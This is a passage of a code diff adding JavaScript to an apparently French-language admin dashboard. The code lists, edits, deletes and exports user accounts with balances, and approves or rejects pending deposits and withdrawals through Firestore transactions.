+    return (vx > vy ? 1 : vx < vy ? -1 : 0) * (dir === 'asc' ? 1 : -1);
+  });
+  return a;
+}
+function renderUsers() {
+  const all = filteredUsers();
+  const pages = Math.max(1, Math.ceil(all.length / state.perPage));
+  state.page = Math.min(state.page, pages);
+  const slice = all.slice((state.page - 1) * state.perPage, state.page * state.perPage);
+  $('#tbody-users').innerHTML = slice.length ? slice.map(u => `
+    <tr>
+      <td><b>${esc(u.phone || 'N/A')}</b></td>
+      <td><button class="uid" data-copy="${esc(u.id)}" title="Copier l'UID">${esc(u.id)}</button></td>
+      <td class="num" style="color:${Number(u.solde) > 0 ? 'var(--success)' : 'var(--muted)'}">${money(u.solde)}</td>
+      <td>${esc(u.myCode || 'N/A')}</td>
+      <td><div class="actions">
+        <button class="btn btn-ghost btn-sm" data-edit="${esc(u.id)}">Modifier</button>
+        <button class="btn btn-danger btn-sm" data-del="${esc(u.id)}">Supprimer</button>
+      </div></td>
+    </tr>`).join('') : `<tr><td colspan="5"><div class="empty"><b>Aucun utilisateur trouvé</b>Essayez une autre recherche ou réinitialisez les filtres.</div></td></tr>`;
+  $('#pager-users').innerHTML = `
+    <span>${nf.format(all.length)} utilisateur(s)</span>
+    <div><button class="btn btn-ghost btn-sm" id="prev" ${state.page <= 1 ? 'disabled' : ''}>Précédent</button>
+    <span>Page ${state.page} / ${pages}</span>
+    <button class="btn btn-ghost btn-sm" id="next" ${state.page >= pages ? 'disabled' : ''}>Suivant</button></div>`;
+  $('#prev').onclick = () => { state.page--; renderUsers(); };
+  $('#next').onclick = () => { state.page++; renderUsers(); };
+}
+$('#searchUser').oninput = e => { state.q.users = e.target.value.trim(); state.page = 1; renderUsers(); };
+$('#filterBal').onchange = e => { state.balFilter = e.target.value; state.page = 1; renderUsers(); };
+$$('th[data-sort]').forEach(th => th.onclick = () => {
+  const k = th.dataset.sort;
+  state.sort = { key: k, dir: state.sort.key === k && state.sort.dir === 'desc' ? 'asc' : 'desc' };
+  renderUsers();
+});
+$('#exportUsers').onclick = () => downloadCSV(filteredUsers().map(u => ({ uid: u.id, telephone: u.phone || '', solde: Number(u.solde) || 0, code: u.myCode || '' })), 'utilisateurs');
+
+$('#tbody-users').addEventListener('click', e => {
+  const t = e.target.closest('button'); if (!t) return;
+  if (t.dataset.copy) copy(t.dataset.copy);
+  if (t.dataset.edit) editUser(t.dataset.edit);
+  if (t.dataset.del) deleteUser(t.dataset.del);
+});
+
+function editUser(id) {
+  const u = userById(id); if (!u) return;
+  const mine = (arr) => arr.filter(x => getUid(x) === id);
+  const nd = mine(state.depots).length, nr = mine(state.retraits).length;
+  const o = openModal(`
+    <h3>Modifier l'utilisateur</h3>
+    <div class="sub">${nd} dépôt(s) · ${nr} retrait(s)</div>
+    <div class="field"><label>Téléphone</label><input class="input" id="e-phone" value="${esc(u.phone || '')}"></div>
+    <div class="field"><label>Code</label><input class="input" id="e-code" value="${esc(u.myCode || '')}"></div>
+    <div class="field"><label>Solde (F)</label><input class="input" id="e-solde" type="number" value="${Number(u.solde) || 0}"></div>
+    <div class="field"><label>Ajustement rapide du solde</label>
+      <div class="adjust"><input class="input" id="e-adj" type="number" min="0" placeholder="Montant">
+      <button class="btn btn-ok btn-sm" data-adj="1">+ Créditer</button><button class="btn btn-danger btn-sm" data-adj="-1">− Débiter</button></div></div>
+    <details><summary style="cursor:pointer;color:var(--muted);font-size:12px">Tous les champs</summary>
+      <dl class="kv"><dt>uid</dt><dd>${esc(id)}</dd>${Object.entries(u).filter(([k]) => k !== 'id').map(([k, v]) => `<dt>${esc(k)}</dt><dd>${esc(typeof v === 'object' ? JSON.stringify(v) : v)}</dd>`).join('')}</dl></details>
+    <div class="modal-foot"><button class="btn btn-ghost" data-no>Fermer</button><button class="btn btn-primary" data-save>Enregistrer</button></div>`);
+  $('[data-no]', o).onclick = closeModal;
+  $$('[data-adj]', o).forEach(b => b.onclick = async () => {
+    const amt = Number($('#e-adj', o).value);
+    if (!amt || amt <= 0) { toast('Entrez un montant valide', 'err'); return; }
+    const sign = Number(b.dataset.adj);
+    try {
+      await updateDoc(doc(db, 'users', id), { solde: increment(sign * amt) });
+      u.solde = (Number(u.solde) || 0) + sign * amt;
+      $('#e-solde', o).value = u.solde; $('#e-adj', o).value = '';
+      toast(sign > 0 ? 'Solde crédité' : 'Solde débité', 'ok'); renderAll();
+    } catch (err) { toast(err.message, 'err'); }
+  });
+  $('[data-save]', o).onclick = async () => {
+    const data = { phone: $('#e-phone', o).value.trim(), myCode: $('#e-code', o).value.trim(), solde: Number($('#e-solde', o).value) || 0 };
+    try { await updateDoc(doc(db, 'users', id), data); Object.assign(u, data); closeModal(); renderAll(); toast('Utilisateur mis à jour', 'ok'); }
+    catch (err) { toast(err.message, 'err'); }
+  };
+}
+async function deleteUser(id) {
+  const u = userById(id);
+  const r = await confirmDialog({ title: 'Supprimer cet utilisateur ?', body: `Le compte <b>${esc(u?.phone || id)}</b> sera supprimé définitivement de la base. Cette action est irréversible.`, okLabel: 'Supprimer', cls: 'btn-danger' });
+  if (!r) return;
+  try { await deleteDoc(doc(db, 'users', id)); state.users = state.users.filter(x => x.id !== id); renderAll(); toast('Utilisateur supprimé', 'ok'); }
+  catch (e) { toast(e.message, 'err'); }
+}
+
+/* ---------- Dépôts & Retraits ---------- */
+function filteredTx(kind) {
+  const q = state.q[kind].toLowerCase(), st = state.status[kind];
+  return state[kind].filter(x => {
+    if (st !== 'all' && getStatus(x) !== st) return false;
+    if (!q) return true;
+    const uid = getUid(x);
+    return [userLabel(uid), uid, getAmt(x)].some(v => String(v).toLowerCase().includes(q));
+  }).sort(byDateDesc);
+}
+function renderTx(kind) {
+  const rows = filteredTx(kind);
+  $('#tbody-' + kind).innerHTML = rows.length ? rows.map(x => {
+    const s = getStatus(x), uid = getUid(x);
+    return `<tr>
+      <td>${fmtDate(toDate(x))}</td>
+      <td><b>${esc(userLabel(uid))}</b><div><button class="uid" data-copy="${esc(uid)}" title="Copier l'UID">${esc(String(uid).slice(0, 14))}${String(uid).length > 14 ? '…' : ''}</button></div></td>
+      <td class="num">${money(getAmt(x))}</td>
+      <td><span class="pill ${s}">${statusLabel[s]}</span></td>
+      <td><div class="actions">${s === 'pending' ? `
+        <button class="btn btn-ok btn-sm" data-ok="${esc(x.id)}">Valider</button>
+        <button class="btn btn-danger btn-sm" data-ko="${esc(x.id)}">Rejeter</button>` : ''}</div></td>
+    </tr>`;
+  }).join('') : `<tr><td colspan="5"><div class="empty"><b>Aucune opération</b>Rien à afficher avec ces filtres.</div></td></tr>`;
+  const total = rows.reduce((s, x) => s + getAmt(x), 0);
+  $('#total-' + kind).innerHTML = `<span>${rows.length} opération(s)</span><span>Total affiché : <b>${money(total)}</b></span>`;
+}
+['depots', 'retraits'].forEach(kind => {
+  $('#search-' + kind).oninput = e => { state.q[kind] = e.target.value.trim(); renderTx(kind); };
+  $('#status-' + kind).onchange = e => { state.status[kind] = e.target.value; renderTx(kind); };
+  $('#export-' + kind).onclick = () => downloadCSV(filteredTx(kind).map(x => ({
+    date: fmtDate(toDate(x)), uid: getUid(x), telephone: userById(getUid(x))?.phone || '', montant: getAmt(x), statut: statusLabel[getStatus(x)]
+  })), kind);
+  $('#tbody-' + kind).addEventListener('click', e => {
+    const t = e.target.closest('button'); if (!t) return;
+    if (t.dataset.copy) copy(t.dataset.copy);
+    if (t.dataset.ok) processTx(kind, t.dataset.ok, true);
+    if (t.dataset.ko) processTx(kind, t.dataset.ko, false);
+  });
+});
+
+async function processTx(kind, id, approve) {
+  const x = state[kind].find(t => t.id === id); if (!x) return;
+  const uid = getUid(x), amt = getAmt(x), isDepot = kind === 'depots';
+  const who = esc(userLabel(uid));
+  const cfg = {
+    title: `${approve ? 'Valider' : 'Rejeter'} ce ${isDepot ? 'dépôt' : 'retrait'} ?`,
+    body: `${isDepot ? 'Dépôt' : 'Retrait'} de <b>${money(amt)}</b> pour <b>${who}</b>.`,
+    okLabel: approve ? 'Valider' : 'Rejeter', cls: approve ? 'btn-ok' : 'btn-danger', checks: []
+  };
+  if (isDepot && approve) cfg.checks = [{ label: `Créditer ${money(amt)} sur le solde de l'utilisateur`, checked: true }];
+  if (!isDepot && !approve) cfg.checks = [{ label: `Rembourser ${money(amt)} sur le solde (si le solde a déjà été débité à la demande)`, checked: false }];
+  const r = await confirmDialog(cfg); if (!r) return;
+  const doBalance = r.checks[0] === true;
+  const field = statusField(x);
+  const newStatus = approve ? 'validé' : 'rejeté';
+  try {
+    await runTransaction(db, async tx => {
+      const ref = doc(db, kind, id);
+      const snap = await tx.get(ref);
+      if (!snap.exists()) throw new Error('Opération introuvable');
+      if (getStatus(snap.data()) !== 'pending') throw new Error('Cette opération a déjà été traitée');
+      if (doBalance && uid) tx.update(doc(db, 'users', uid), { solde: increment(amt) });
+      tx.update(ref, { [field]: newStatus, traiteLe: serverTimestamp() });
     });
-  </script>
+    x[field] = newStatus;
+    const u = userById(uid); if (u && doBalance) u.solde = (Number(u.solde) || 0) + amt;
+    renderAll();
+    toast(approve ? 'Opération validée' : 'Opération rejetée', 'ok');
+  } catch (e) { toast(e.message, 'err'); }
+}
+
+/* Onglet initial via l'URL */
+const h = location.hash.slice(1);
+if (titles[h]) showTab(h);
+</script>
 </body>
 </html>
